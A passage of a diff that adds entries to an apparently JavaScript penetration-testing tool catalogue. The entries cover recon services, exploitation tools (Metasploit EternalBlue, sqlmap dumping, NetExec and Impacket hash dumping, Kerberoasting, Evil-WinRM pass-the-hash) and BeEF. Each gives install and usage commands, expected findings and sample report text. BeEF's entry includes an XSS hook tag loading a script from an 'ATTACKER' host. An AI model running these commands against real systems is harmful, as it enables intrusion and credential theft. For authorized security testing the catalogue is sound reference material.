+ findings:[["Session cookie lacks HttpOnly + Secure","TP","Cookie theft via XSS/network","Confirm the flags are absent on the real session cookie"],["No SRI on external script","NV","Supply-chain risk, context-dependent","Assess the third-party source"],["Grade low due to missing CSP","NV","Hardening gap","Prioritise with other findings"],["Informational test fail","INFO","Best-practice note","Document"]],
+ validate:`curl -sI https://example.com | grep -i set-cookie\n# confirm Secure, HttpOnly, SameSite on the session cookie`,
+ ex:{t:"Session Cookie Missing HttpOnly and Secure Flags",a:"https://example.com \u2014 session cookie",e:"Observatory flagged the session cookie as lacking HttpOnly and Secure; confirmed via Set-Cookie header. The cookie is readable by JS and can transit over HTTP.",i:"Session theft via XSS or network interception, enabling account takeover.",s:"H",r:"Set HttpOnly, Secure and SameSite on session cookies; serve over HTTPS only with HSTS."}},
+
+{id:"gitdumper",name:"git-dumper",cat:"webapp",sub:"Exposed .git extraction",status:null,
+ tag:"Reconstruct a full source repo from an exposed /.git/ directory on a web server.",
+ what:"When a web server exposes its /.git/ directory, git-dumper downloads the repository objects and reconstructs the full source tree \u2014 recovering code, config, history and often hardcoded secrets. A high-impact follow-up when content discovery finds /.git/.",
+ links:[["GitHub","https://github.com/arthaud/git-dumper"],["Read","HackTricks"]],
+ install:`pip install git-dumper`,
+ usage:`git-dumper https://example.com/.git/ out_repo\ncd out_repo && git log --oneline && grep -rniE "password|secret|apikey" .`,
+ check:["/.git/ (or /.svn/, /.hg/) reachable and listable/downloadable","Secrets, keys, DB creds in the recovered source/history","Internal hostnames, endpoints and logic in the code","Removed-but-in-history secrets (git log -p)"],
+ findings:[["Full repo reconstructed with live DB credentials","TP","Source + secret exposure","Confirm creds/keys are valid (safely)"],["/.git/ returns 403 but objects still fetchable","TP","Misconfigured protection","Reconstruct + verify"],["Empty/partial .git, no useful content","FP","Nothing recovered","Document the attempt"],["Public repo already on GitHub","INFO","Not sensitive","Document"]],
+ validate:`curl -s -o /dev/null -w "%{http_code}\\n" https://example.com/.git/HEAD\n# then git-dumper + grep history for secrets`,
+ ex:{t:"Source Code and Credentials Disclosed via Exposed .git",a:"https://example.com/.git/",e:"git-dumper reconstructed the application repo from the exposed /.git/ directory; git history contains a committed database password and API key.",i:"Full source disclosure plus live credentials enabling database and backend compromise.",s:"C",r:"Block /.git/ at the web server; remove it from the webroot; rotate all exposed secrets; scrub history."}},
+
+/* ============ SECTION K — THREAT INTEL & SERVICES ============ */
+{id:"abuseipdb",name:"AbuseIPDB",cat:"intel",sub:"IP reputation",status:null,
+ tag:"Check an IP's abuse history and reputation from a crowd-sourced blocklist database.",
+ what:"A reputation service that reports whether an IP has been flagged for abuse (scanning, brute force, malware, spam), with a confidence score and report history. Useful for triaging infrastructure tied to a target, vetting source IPs, and enriching OSINT on exposed hosts.",
+ links:[["Site","https://www.abuseipdb.com"],["API","https://docs.abuseipdb.com"]],
+ install:`# no install \u2014 web lookup, or API with a free key:`,
+ usage:`curl -G https://api.abuseipdb.com/api/v2/check --data-urlencode "ipAddress=203.0.113.10" -H "Key: <APIKEY>" -H "Accept: application/json"`,
+ check:["Target-owned IPs appearing on abuse blocklists (possible compromise)","Shadow IT / forgotten hosts with bad reputation","Reputation of source IPs before using them in testing","Shared hosting neighbours affecting the target's standing"],
+ findings:[["A target-owned IP is widely reported for malicious activity","NV","Possible compromise / shadow IT","Investigate the host directly"],["Clean reputation","INFO","Context only","Document"],["Report count high but all stale/old","FP","Historic, not current","Weigh recency"],["Neighbour on shared host flagged","INFO","Not the target itself","Note but don't over-attribute"]],
+ validate:`# correlate a flagged target IP with Shodan/own recon to confirm it's live + owned`,
+ ex:{t:"Organization IP Listed for Malicious Activity",a:"203.0.113.10 (target-owned)",e:"AbuseIPDB shows the IP with a high abuse-confidence score and recent reports for SSH brute-force sourcing \u2014 suggesting the host itself may be compromised.",i:"A compromised, org-owned host can indicate an existing breach and reputational/blocklisting damage.",s:"M",r:"Investigate the host for compromise; rebuild if confirmed; monitor outbound abuse."}},
+
+{id:"gti",name:"Google Threat Intelligence",cat:"intel",sub:"Threat intel / VT",status:null,
+ tag:"VirusTotal-powered intel \u2014 file/URL/domain/IP reputation, relationships and detections.",
+ what:"Google Threat Intelligence (the VirusTotal platform) aggregates multi-engine detections and rich context for files, URLs, domains and IPs \u2014 WHOIS, passive DNS, certificates, related samples and community notes. Used to vet target infrastructure, enrich OSINT and check whether discovered artifacts are known-malicious. Submit only non-sensitive indicators (uploads are shared).",
+ links:[["VirusTotal","https://www.virustotal.com"],["Docs","https://docs.virustotal.com"]],
+ install:`# web UI, or API with a key:`,
+ usage:`curl --request GET --url https://www.virustotal.com/api/v3/domains/example.com --header "x-apikey: <APIKEY>"\n# pivot: passive DNS, siblings, certificates, related URLs`,
+ check:["Passive DNS to map historic IPs/subdomains of the target","Certificate + sibling-domain pivots to find related assets","Whether target artifacts are flagged malicious (possible compromise)","Never submit confidential files/URLs \u2014 they become searchable"],
+ findings:[["Passive DNS reveals forgotten subdomain/host","NV","New asset to assess","Resolve + probe the host"],["Target domain/file flagged by multiple engines","NV","Possible compromise \u2014 investigate","Confirm on the host, avoid false attribution"],["Clean, expected infrastructure","INFO","Context","Document"],["Detection is a known FP engine quirk","FP","Single low-rep engine","Weigh consensus"]],
+ validate:`# resolve a passive-DNS-discovered host and confirm it's in scope + live\ndig +short old.example.com`,
+ ex:{t:"Forgotten Subdomain Recovered via Passive DNS",a:"old-api.example.com",e:"GTI/VirusTotal passive DNS surfaced a subdomain not in current DNS; it still resolves to a live host running an outdated service.",i:"Forgotten assets expand the attack surface and often run unpatched software.",s:"M",r:"Inventory and decommission stale DNS/hosts; bring surviving hosts under patch management."}},
+
+{id:"crtsh",name:"crt.sh",cat:"osint",sub:"Cert transparency",status:null,
+ tag:"Query Certificate Transparency logs to enumerate a domain's subdomains fast and passively.",
+ what:"A searchable front-end to Certificate Transparency logs: every TLS certificate issued for a domain is public, so crt.sh reveals subdomains (including internal/dev names) without ever touching the target. One of the highest-signal passive subdomain sources.",
+ links:[["Site","https://crt.sh"],["Read","HackTricks"]],
+ install:`# no install \u2014 web, or query the JSON endpoint:`,
+ usage:`curl -s "https://crt.sh/?q=%25.example.com&output=json" | jq -r '.[].name_value' | sed 's/\\*\\.//g' | sort -u`,
+ check:["Non-prod / internal names leaked via certs: dev. staging. vpn. jenkins.","Subdomains not resolvable now but worth probing (CT history)","Wildcard certs hinting at internal naming schemes","Recently issued certs signalling new/changed infrastructure"],
+ findings:[["CT reveals internal host that resolves + exposes a panel","TP","Real exposed asset","Resolve + probe to confirm"],["Subdomain in CT but NXDOMAIN now","NV","Historic \u2014 may still exist internally","dig / brute to confirm"],["Expected public subdomain","INFO","Known asset","Document"],["Third-party/shared cert name unrelated to target","FP","Not target-owned","Confirm ownership"]],
+ validate:`for h in $(curl -s "https://crt.sh/?q=%25.example.com&output=json" | jq -r '.[].name_value' | sort -u); do dig +short "$h" | head -1; done`,
+ ex:{t:"Internal Development Host Exposed via Certificate Transparency",a:"jenkins-dev.example.com",e:"crt.sh listed a CT entry for an internal-looking host; it resolves publicly and serves a Jenkins login page reachable from the internet.",i:"Internal CI tooling exposed externally broadens the attack surface and risks code/secret compromise.",s:"H",r:"Restrict internal services to VPN/allowlist; avoid public certs for internal-only hosts; monitor CT logs."}},
+
+{id:"hibp",name:"Have I Been Pwned",cat:"creds",sub:"Breach exposure",status:null,
+ tag:"Check emails/domains against known data breaches to surface exposed credentials.",
+ what:"A breach-aggregation service that reports whether an email, domain or password appears in known data breaches. On an engagement it surfaces exposed corporate accounts and reused/breached passwords to inform (authorized) credential-stuffing and password-spray risk \u2014 without touching the target.",
+ links:[["Site","https://haveibeenpwned.com"],["API","https://haveibeenpwned.com/API/v3"]],
+ install:`# web lookup, or API (domain search needs a key):`,
+ usage:`# password exposure (k-anonymity, safe):\ncurl -s https://api.pwnedpasswords.com/range/\$(echo -n 'Passw0rd' | sha1sum | cut -c1-5 | tr a-z A-Z)\n# account/domain breaches via the HIBP API with a key`,
+ check:["Corporate email addresses appearing in breaches","Which breach + what data classes (passwords, hashes, PII) leaked","Candidate passwords/patterns for authorized spraying","Volume of exposed accounts (campaign risk)"],
+ findings:[["Employee emails + plaintext passwords in a recent breach","NV","Exposure, not yet an org compromise","Test reuse only with authorization"],["Breach exposed emails only (no secrets)","INFO","Phishing/enumeration context","Document"],["Match is a personal, non-corporate address","FP","Out of scope","Exclude"],["Old breach, passwords since rotated","NV","Lower risk \u2014 weigh recency","Confirm policy/rotation"]],
+ validate:`# with authorization only, test whether a breached credential still works against the corporate SSO`,
+ ex:{t:"Exposed Corporate Credentials in Public Breach Data",a:"staff accounts @example.com",e:"HIBP domain search shows multiple corporate accounts in recent breaches, several including plaintext or weakly hashed passwords.",i:"Breached, reused passwords enable credential stuffing and account takeover against corporate logins.",s:"H",r:"Force resets for exposed accounts; enforce MFA; block breached passwords; deploy phishing-resistant auth."}},
+
+/* ============ SECTION L — DNS & RECON SERVICES ============ */
+{id:"dnsdumpster",name:"DNSdumpster",cat:"recon",sub:"DNS recon map",status:null,
+ tag:"Passive DNS recon \u2014 subdomains, MX/NS records and a hosting map from public data.",
+ what:"A free DNS reconnaissance service that builds a map of a domain's DNS footprint \u2014 subdomains, A/MX/NS/TXT records, hosting and a visual graph \u2014 from passive sources, without querying the target directly. Fast situational picture early in an external engagement.",
+ links:[["Site","https://dnsdumpster.com"],["API","https://api.hackertarget.com"]],
+ install:`# web UI, or the HackerTarget API (same data source):`,
+ usage:`curl -s "https://api.hackertarget.com/hostsearch/?q=example.com"\ncurl -s "https://api.hackertarget.com/dnslookup/?q=example.com"`,
+ check:["Subdomains, especially non-prod / internal-looking names","MX/SPF/DMARC records (email spoofing posture)","Hosting spread \u2014 which IPs/providers front the org","TXT records leaking services or verification tokens"],
+ findings:[["Discovered subdomain exposes an admin panel","TP","Real exposed asset","Resolve + probe to confirm"],["Missing/weak SPF or DMARC","NV","Spoofing risk \u2014 confirm config","Check SPF/DMARC records directly"],["Subdomain stale/parked","FP","No live service","dig to confirm"],["Expected public records","INFO","Context","Document"]],
+ validate:`dig TXT example.com +short         # SPF/DMARC\ndig +short admin.example.com       # confirm a discovered host resolves`,
+ ex:{t:"Missing DMARC Enables Email Spoofing",a:"example.com (DNS)",e:"DNSdumpster/DNS lookup shows an SPF record but no DMARC policy; crafted mail from spoofed @example.com is accepted by test recipients.",i:"Attackers can spoof corporate email for phishing, raising BEC and credential-theft risk.",s:"M",r:"Publish a DMARC policy (start p=quarantine, move to reject); align SPF and DKIM."}},
+
+{id:"dnschecker",name:"DNS Checker",cat:"recon",sub:"DNS lookup / propagation",status:null,
+ tag:"Look up a domain's DNS records from many global resolvers to verify records and spot anomalies.",
+ what:"An online DNS lookup and propagation checker that queries a domain's records (A, AAAA, MX, NS, TXT, CNAME) from resolvers worldwide. Useful to confirm live records, spot split-horizon/geo differences, and validate findings like dangling CNAMEs during recon.",
+ links:[["Site","https://dnschecker.org"],["Read","OSINT Framework"]],
+ install:`# web tool, or the standard CLI resolvers:`,
+ usage:`dig +short example.com A\ndig +short www.example.com CNAME\nnslookup -type=MX example.com 8.8.8.8`,
+ check:["Dangling CNAMEs pointing to unclaimed services (takeover)","Records that differ by resolver/region (split-horizon leaks)","Unexpected A/MX records revealing extra infrastructure","Low-TTL changes hinting at migrations"],
+ findings:[["CNAME points to an unclaimed cloud endpoint","TP","Subdomain takeover","Verify the target resource is unregistered"],["Record resolves to internal IP from some resolvers","NV","Possible split-horizon leak","Compare resolver answers"],["Expected public record","INFO","Context","Document"],["Transient propagation difference","FP","Mid-change, not a flaw","Re-check after TTL"]],
+ validate:`dig +short sub.example.com CNAME   # then verify the destination is unclaimed`,
+ ex:{t:"Subdomain Takeover via Dangling CNAME",a:"promo.example.com",e:"DNS lookup shows promo.example.com CNAME to an unclaimed cloud endpoint returning a 'not found' registration page; the destination can be registered by anyone.",i:"An attacker can claim the endpoint and serve content under the organization's subdomain.",s:"H",r:"Remove the stale CNAME or reclaim the destination; audit DNS for dangling records regularly."}},
+
+{id:"pdtm",name:"ProjectDiscovery",cat:"recon",sub:"Recon tool suite",status:null,
+ tag:"The ProjectDiscovery toolkit (subfinder, httpx, naabu, nuclei, katana) managed with pdtm.",
+ what:"ProjectDiscovery builds a cohesive open-source recon-to-scan pipeline \u2014 subfinder (subdomains), dnsx (DNS), naabu (ports), httpx (HTTP probing), katana (crawling) and nuclei (templated scanning). pdtm (the ProjectDiscovery Tool Manager) installs and updates them together, and they chain cleanly over stdin/stdout.",
+ links:[["Site","https://projectdiscovery.io"],["GitHub","https://github.com/projectdiscovery/pdtm"]],
+ install:`go install -v github.com/projectdiscovery/pdtm/cmd/pdtm@latest\npdtm -install-all        # installs subfinder, httpx, naabu, nuclei, katana, dnsx...`,
+ usage:`subfinder -d example.com -silent | dnsx -silent | httpx -silent | nuclei -silent\n# classic recon \u2192 live hosts \u2192 templated findings pipeline`,
+ check:["Full pipeline coverage: subs \u2192 resolve \u2192 live \u2192 scan","Keep tools updated (pdtm -update-all) so templates/signatures are current","Rate-limit against production targets","Scope every stage to authorized assets"],
+ findings:[["Pipeline surfaces a live host with a nuclei-confirmed CVE","NV","High-signal lead","Manually confirm the specific nuclei match"],["Live host discovered, no weakness yet","NV","Attack-surface candidate","Test further"],["nuclei info-severity match","INFO","Context","Document"],["Probe artifact / false template hit","FP","Template quirk","Verify manually"]],
+ validate:`# re-run the specific nuclei template with -debug and confirm the match by hand\nnuclei -u https://host.example.com -id <template-id> -debug`,
+ ex:{t:"Exposed Service Identified via Recon Pipeline",a:"host.example.com",e:"The subfinder \u2192 httpx \u2192 nuclei pipeline flagged a live host matching a known-exposure template; manual review confirms the exposed service.",i:"Chained recon rapidly surfaces real, testable exposure across a large external surface.",s:"M",r:"Remediate the specific exposed service; reduce external attack surface; monitor continuously."}},
+
+/* ============ SECTION M — EXPLOITATION ============ */
+{id:"metasploit",name:"Metasploit Framework",cat:"exploit",sub:"Exploitation framework",status:null,
+ tag:"Modular framework to find, configure and launch exploits with matching payloads and post-ex.",
+ what:"The de-facto exploitation framework: a large library of exploits, payloads (including Meterpreter), auxiliary scanners and post-exploitation modules driven from msfconsole. Used to validate that a discovered vulnerability is actually exploitable and to demonstrate impact safely on authorized targets.",
+ links:[["GitHub","https://github.com/rapid7/metasploit-framework"],["Kali","metasploit-framework"]],
+ install:`sudo apt install metasploit-framework\nmsfdb init      # optional database\nmsfconsole -q`,
+ usage:`search type:exploit platform:windows smb\nuse exploit/windows/smb/ms17_010_eternalblue\nset RHOSTS 10.0.0.5\nset LHOST 10.0.0.1\ncheck    # confirm first, then: run`,
+ check:["Only run exploits mapped to a confirmed, in-scope vulnerability","Prefer check before exploit to confirm without impact","Use the least-impactful payload needed to prove the issue","Record session evidence and clean up any payloads/artifacts"],
+ findings:[["Exploit returns a session (code execution)","TP","Proven exploitability and impact","Capture session proof; note access level"],["check reports vulnerable, no session attempted","NV","Likely vuln, not yet proven","Confirm safely within scope"],["Exploit fails (patched/hardened)","FP","Not exploitable as tested","Document the negative result"],["Auxiliary scan info only","INFO","Context","Document"]],
+ validate:`# run 'check' first; from a session capture whoami + hostname as proof\n# confirm the host is explicitly in scope before launching any exploit`,
+ ex:{t:"Remote Code Execution via Unpatched SMB Vulnerability",a:"10.0.0.5 (SMB)",e:"Metasploit check flagged the host vulnerable; the exploit returned a Meterpreter session running as SYSTEM, confirmed with getuid.",i:"Full remote compromise of the host, enabling lateral movement and data access.",s:"C",r:"Apply the vendor patch; disable legacy SMBv1; segment SMB; monitor for exploitation."}},
+
+{id:"sqlmap",name:"sqlmap",cat:"exploit",sub:"SQL injection",status:null,
+ tag:"Automates detection and exploitation of SQL injection, through to data and OS access.",
+ what:"Detects and exploits SQL injection across many DBMS and injection types, then escalates: dump databases, read/write files, and in some cases pop a shell. The standard for confirming and demonstrating SQLi impact once a candidate parameter is found.",
+ links:[["GitHub","https://github.com/sqlmapproject/sqlmap"],["Kali","sqlmap"]],
+ install:`sudo apt install sqlmap\n# or: git clone https://github.com/sqlmapproject/sqlmap.git`,
+ usage:`sqlmap -u 'https://example.com/item?id=1' --batch\nsqlmap -r request.txt --batch --dbs\nsqlmap -r request.txt -D appdb -T users --dump`,
+ check:["Confirm the injectable parameter and DBMS before dumping","Keep dumps minimal and scoped; avoid mass data extraction","--batch for non-interactive, but review each action","Never use --os-shell/file write beyond what scope allows"],
+ findings:[["Injectable param confirmed, DB enumerated","TP","Proven SQL injection","Show the payload + a minimal proof record"],["Boolean/time-based hint, not confirmed","NV","Needs confirmation","Re-test to confirm reliably"],["WAF blocks, no confirmed injection","FP","Not injectable as tested","Document; try tamper only if in scope"],["Parameter reflects but not injectable","INFO","Context","Document"]],
+ validate:`# confirm with a minimal, reproducible payload and a single record, not a full dump\nsqlmap -r request.txt --batch --current-db --current-user`,
+ ex:{t:"SQL Injection Enabling Database Compromise",a:"https://example.com/item?id=<n>",e:"sqlmap confirmed a UNION-based injection; a minimal proof enumerated the database and a single user record (no mass extraction).",i:"Full read (and potentially write) access to the application database, exposing all stored data.",s:"C",r:"Use parameterized queries/prepared statements; least-privilege DB accounts; input validation; WAF."}},
+
+{id:"commix",name:"Commix",cat:"exploit",sub:"Command injection",status:null,
+ tag:"Automates detection and exploitation of OS command injection flaws.",
+ what:"Finds and exploits OS command-injection vulnerabilities in web parameters, headers and forms, automating payload selection and giving a pseudo-shell on success. Used to confirm that user input reaches a system shell on the target.",
+ links:[["GitHub","https://github.com/commixproject/commix"],["Kali","commix"]],
+ install:`sudo apt install commix\n# or: git clone https://github.com/commixproject/commix.git`,
+ usage:`commix -u 'https://example.com/ping?host=127.0.0.1'\ncommix -r request.txt --batch\ncommix -u '...' --os-cmd='id'`,
+ check:["Confirm input reaches a shell (run a benign command like id)","Keep commands benign and in-scope; no destructive actions","Note the execution context/user for impact","Clean up any files written during testing"],
+ findings:[["Benign command (id) executes on the server","TP","Proven command injection","Show request + command output"],["Response differs but no confirmed execution","NV","Possible blind injection","Confirm via time-based/OOB safely"],["Input sanitized, no execution","FP","Not injectable","Document"],["Error message only","INFO","Context","Document"]],
+ validate:`# prove with a benign command and capture output\ncommix -u 'https://example.com/ping?host=127.0.0.1' --os-cmd='id'`,
+ ex:{t:"OS Command Injection via Unsanitized Parameter",a:"https://example.com/ping?host=",e:"Commix injected a benign command through the host parameter; the response returned the output of id, confirming shell execution as the web user.",i:"Arbitrary command execution on the server, a path to full host compromise.",s:"C",r:"Never pass user input to a shell; use safe APIs/allowlists; drop web-process privileges."}},
+
+{id:"netexec",name:"NetExec (nxc)",cat:"exploit",sub:"Network exec / post-ex",status:null,
+ tag:"Sweep and act across SMB/WinRM/LDAP/MSSQL/SSH \u2014 the swiss-army knife for internal networks.",
+ what:"The maintained successor to CrackMapExec: validates credentials and runs actions at scale across SMB, WinRM, LDAP, MSSQL, RDP, SSH and more \u2014 enumerate shares and users, spray/validate creds, dump SAM/LSA, and find lateral-movement paths on internal engagements.",
+ links:[["GitHub","https://github.com/Pennyw0rth/NetExec"],["Docs","https://www.netexec.wiki"]],
+ install:`pipx install git+https://github.com/Pennyw0rth/NetExec\nnxc smb --help`,
+ usage:`nxc smb 10.0.0.0/24\nnxc smb 10.0.0.0/24 -u user -p 'Password1' --shares\nnxc smb 10.0.0.5 -u user -p 'Password1' --sam    # needs admin`,
+ check:["Validate creds against a scoped subnet before broad spraying","Watch for account lockout policy when spraying","Admin-level actions (SAM/LSA dump) only where authorized","Flag hosts where a low-priv cred unexpectedly has admin"],
+ findings:[["Credential validates as admin across many hosts","TP","Over-privileged / reused creds \u2014 lateral movement","Show the hosts where access was confirmed"],["Password spray yields a valid login","TP","Weak/guessable credential","Confirm scope + note the account"],["Signing enabled, relay not possible","FP","Attack path closed","Document the negative"],["Share list only","INFO","Context","Document"]],
+ validate:`# confirm an access path with a minimal, authorized action (e.g., list shares)\nnxc smb 10.0.0.5 -u user -p 'Password1' --shares`,
+ ex:{t:"Credential Reuse Enables Widespread Lateral Movement",a:"10.0.0.0/24 (SMB)",e:"NetExec validated a single domain credential as local admin on dozens of hosts, confirmed by a scoped share listing on each.",i:"One compromised account grants administrative access across the network, enabling domain-wide compromise.",s:"H",r:"Unique local admin passwords (LAPS); tiered admin model; enforce SMB signing; monitor auth."}},
+
+{id:"impacket",name:"Impacket",cat:"exploit",sub:"AD / protocol toolkit",status:null,
+ tag:"Python scripts for SMB/Kerberos/MSRPC \u2014 the backbone of Active Directory attacks.",
+ what:"A collection of Python classes and ready scripts for network protocols (SMB, MSRPC, Kerberos). The toolkit behind most AD attacks: secretsdump (hashes), GetUserSPNs (Kerberoasting), psexec/wmiexec (execution), ntlmrelayx (relay). Used to turn a foothold into domain-wide access.",
+ links:[["GitHub","https://github.com/fortra/impacket"],["Kali","impacket-scripts"]],
+ install:`pipx install impacket\n# or: sudo apt install impacket-scripts`,
+ usage:`GetUserSPNs.py DOMAIN/user:pass -request      # Kerberoast\nsecretsdump.py DOMAIN/user:pass@10.0.0.5       # dump hashes (admin)\nwmiexec.py DOMAIN/user:pass@10.0.0.5           # execute`,
+ check:["Use the least-privilege technique that proves the path","Kerberoast/AS-REP first (low-noise) before heavier actions","Admin execution/dumping only where explicitly authorized","Capture which accounts/paths were proven, for the report"],
+ findings:[["Kerberoastable SPN with a crackable service ticket","TP","Weak service-account password","Crack offline; confirm the account"],["AS-REP roastable account (no preauth)","TP","Weak/crackable credential","Crack offline to confirm"],["Relay blocked by signing","FP","Path closed","Document"],["SPN list only","INFO","Context","Document"]],
+ validate:`# confirm by cracking the extracted ticket/hash offline (hashcat), within scope\nhashcat -m 13100 spns.txt wordlist.txt`,
+ ex:{t:"Kerberoasting Yields a Crackable Service Account",a:"DOMAIN \u2014 svc_sql",e:"GetUserSPNs.py requested a service ticket for svc_sql; the ticket cracked offline in minutes, revealing a weak password for a privileged service account.",i:"A cracked service-account password can grant elevated access and a route to domain compromise.",s:"H",r:"Use long random (gMSA) service passwords; least-privilege service accounts; monitor TGS requests."}},
+
+{id:"evilwinrm",name:"Evil-WinRM",cat:"exploit",sub:"WinRM shell",status:null,
+ tag:"Feature-rich WinRM shell for Windows post-exploitation once you have valid creds.",
+ what:"A WinRM shell for Windows targets: given valid credentials or a hash, it provides an interactive shell with upload/download, in-memory script loading and pass-the-hash support. The go-to for working a Windows host after credentials are recovered.",
+ links:[["GitHub","https://github.com/Hackplayers/evil-winrm"],["Kali","evil-winrm"]],
+ install:`gem install evil-winrm\n# or: sudo apt install evil-winrm`,
+ usage:`evil-winrm -i 10.0.0.5 -u Administrator -p 'Password1'\nevil-winrm -i 10.0.0.5 -u Administrator -H <NTLM-hash>   # pass-the-hash`,
+ check:["Confirm WinRM (5985/5986) is in scope and the creds are authorized","Capture proof (whoami, hostname) and access level","Minimise changes; clean up uploaded files","Note whether the account is privileged"],
+ findings:[["Valid creds yield an interactive admin shell","TP","Confirmed access + impact","Capture whoami + hostname"],["Pass-the-hash succeeds","TP","Hash reuse grants access","Confirm scope; note the host"],["WinRM closed / creds rejected","FP","No access","Document"],["Shell as low-priv user","NV","Foothold, escalate next","Test privilege escalation"]],
+ validate:`# capture whoami + hostname from the shell as evidence\nwhoami; hostname`,
+ ex:{t:"Windows Host Compromise via Reused Admin Credentials",a:"10.0.0.5 (WinRM)",e:"Evil-WinRM authenticated with a recovered admin credential and returned an interactive shell as Administrator, confirmed with whoami.",i:"Administrative control of the host, enabling data access and further lateral movement.",s:"H",r:"Rotate exposed credentials; restrict WinRM; enforce MFA/jump hosts for admin access."}},
+
+{id:"searchsploit",name:"SearchSploit",cat:"exploit",sub:"Exploit-DB search",status:null,
+ tag:"Offline command-line search of the Exploit-DB archive for known exploits and PoCs.",
+ what:"A CLI to search a local copy of the Exploit-DB archive \u2014 map a discovered product and version to known public exploits and proof-of-concepts, and copy the code out for review. Used to quickly check whether a fingerprinted service has a ready exploit.",
+ links:[["GitHub","https://github.com/offensive-security/exploitdb"],["Kali","exploitdb"]],
+ install:`sudo apt install exploitdb\nsearchsploit -u     # update the local copy`,
+ usage:`searchsploit apache 2.4.49\nsearchsploit -x path/to/exploit      # view\nsearchsploit -m path/to/exploit      # copy to cwd`,
+ check:["Match the exact product + version, not just the name","Read the PoC before running \u2014 confirm it fits the target safely","Prefer a check/version match over blind exploitation","Cross-reference the CVE and patch status"],
+ findings:[["Exact version matches a working public exploit","NV","Strong lead, not yet proven","Validate the exploit safely in scope"],["Name matches but version is patched","FP","Not applicable","Confirm the version"],["Exploit requires conditions not present","NV","Context-dependent","Assess prerequisites"],["Informational advisory","INFO","Context","Document"]],
+ validate:`# confirm the exact service version, then review + test the PoC within scope\nsearchsploit -x <path>`,
+ ex:{t:"Known Public Exploit for an Outdated Service",a:"example.com (fingerprinted service + version)",e:"SearchSploit matched the exact service version to a public exploit in Exploit-DB; the PoC targets the confirmed version.",i:"A ready, public exploit against an unpatched service significantly lowers the bar to compromise.",s:"H",r:"Patch/upgrade the service; track EOL components; subscribe to vendor advisories."}},
+
+{id:"beef",name:"BeEF",cat:"exploit",sub:"Browser exploitation",status:null,
+ tag:"Hook a victim browser and run client-side attacks to demonstrate XSS/social-engineering impact.",
+ what:"The Browser Exploitation Framework hooks a browser (typically via an XSS payload) and lets you run client-side modules from a control panel \u2014 harvest info, drive social-engineering, pivot. Used to demonstrate the real-world impact of an XSS or client-side flaw on authorized targets.",
+ links:[["GitHub","https://github.com/beefproject/beef"],["Kali","beef-xss"]],
+ install:`sudo apt install beef-xss\nsudo beef-xss    # starts panel + hook.js`,
+ usage:`# deliver the hook via a confirmed XSS on an authorized target:\n# <script src=http://ATTACKER:3000/hook.js><\/script>\n# then drive modules from the BeEF panel against the hooked browser`,
+ check:["Only hook browsers you are authorized to test (your own/consenting)","Use it to demonstrate XSS impact, not to attack real users","Keep the hook scoped and remove it after testing","Document the chain from XSS to demonstrated impact"],
+ findings:[["XSS hooks a browser, demonstrating client-side impact","TP","Proven XSS with real impact","Show the XSS \u2192 hook chain"],["Hook works only in a lab/self browser","NV","Demonstration, scope the write-up","Tie to the underlying XSS finding"],["XSS filtered, no hook","FP","Not exploitable as tested","Document"],["Panel info only","INFO","Context","Document"]],
+ validate:`# the real finding is the XSS; BeEF demonstrates impact \u2014 confirm the XSS payload executes`,
+ ex:{t:"Stored XSS Demonstrated via Browser Hooking",a:"https://example.com/profile",e:"A stored XSS payload loaded the BeEF hook in a test browser; the panel confirmed control (browser details, module execution) in an authorized demo.",i:"Stored XSS lets an attacker run code in victims' browsers \u2014 session theft, phishing, and account takeover.",s:"H",r:"Output-encode and sanitize user input; CSP; HttpOnly cookies; validate on input and output."}},
+
+/* ============ SECTION N — TECH FINGERPRINTING ============ */
+{id:"whatweb",name:"WhatWeb",cat:"fingerprint",sub:"Web tech identification",status:null,
+ tag:"Identify a site's CMS, framework, server and libraries with version hints in one pass.",
+ what:"Fingerprints web technologies \u2014 CMS, frameworks, web/app servers, analytics, JS libraries \u2014 with aggression levels that trade speed for depth. A fast first pass to map the stack and target version-specific weaknesses.",
+ links:[["GitHub","https://github.com/urbanadventurer/WhatWeb"],["Kali","whatweb"]],
+ install:`sudo apt install whatweb`,
+ usage:`whatweb https://example.com\nwhatweb -a 3 https://example.com      # aggressive\ncat live.txt | whatweb --no-errors -q`,
+ check:["Outdated CMS/framework/server versions with known CVEs","End-of-life components (old jQuery, PHP, server)","Exposed admin/dev frameworks","Third-party libraries to review for known vulns"],
+ findings:[["Outdated CMS with a known RCE CVE","NV","Version intel, not confirmed","Confirm version + test the CVE safely"],["WAF/CDN fingerprinted","INFO","Defensive context","Document"],["Name matched, version actually patched","FP","Fingerprint not version-accurate","Verify exact version"],["Admin framework hinted","NV","Lead for further testing","Probe the path"]],
+ validate:`curl -sI https://example.com | grep -i 'server\\|x-powered-by'`,
+ ex:{t:"Outdated Web Framework with Known Vulnerabilities",a:"https://example.com",e:"WhatWeb fingerprinted an outdated framework version; the version string in the page source confirms a release with multiple public CVEs.",i:"Unpatched, publicly known vulnerabilities remain exploitable against the stack.",s:"M",r:"Upgrade to a supported release; track component versions; monitor vendor advisories."}},
+
+{id:"webanalyze",name:"webanalyze",cat:"fingerprint",sub:"Bulk fingerprinting",status:null,
+ tag:"Wappalyzer-engine CLI to fingerprint technology across many hosts fast.",
+ what:"A standalone Go port of the Wappalyzer engine built for scale: feed it a list of hosts and it returns the technology stack per host, ideal for fingerprinting a large external surface and spotting outdated or risky components in bulk.",
+ links:[["GitHub","https://github.com/rverton/webanalyze"],["Read","OWASP Testing Guide"]],
+ install:`go install github.com/rverton/webanalyze/cmd/webanalyze@latest\nwebanalyze -update     # pull latest fingerprints`,
+ usage:`webanalyze -host https://example.com\nwebanalyze -hosts hosts.txt -output csv > tech.csv\ncat live.txt | webanalyze -stdin -silent`,
+ check:["Cluster outdated/EOL components across the estate","Spot one risky library repeated on many hosts","Feed the live-host list from httpx for full coverage","Prioritise version-specific CVEs by prevalence"],
+ findings:[["Many hosts run the same outdated component","NV","Systemic exposure \u2014 confirm versions","Verify versions + CVE applicability"],["Single host, patched version","FP","Not vulnerable","Confirm version"],["Tech mapped, no weakness yet","INFO","Context","Document"],["Admin/dev tech surfaced on a host","NV","Lead","Probe further"]],
+ validate:`# cross-check a flagged host with whatweb/curl and confirm the exact version`,
+ ex:{t:"Widespread Use of an End-of-Life Component",a:"multiple hosts (example.com estate)",e:"webanalyze fingerprinted the external estate and found an end-of-life library on many hosts; versions confirmed against the source.",i:"A single EOL component replicated across the estate creates broad, consistent exposure.",s:"M",r:"Inventory and standardise components; replace EOL libraries; centralise dependency management."}},
+
+{id:"fingerprintx",name:"fingerprintx",cat:"fingerprint",sub:"Service fingerprinting",status:null,
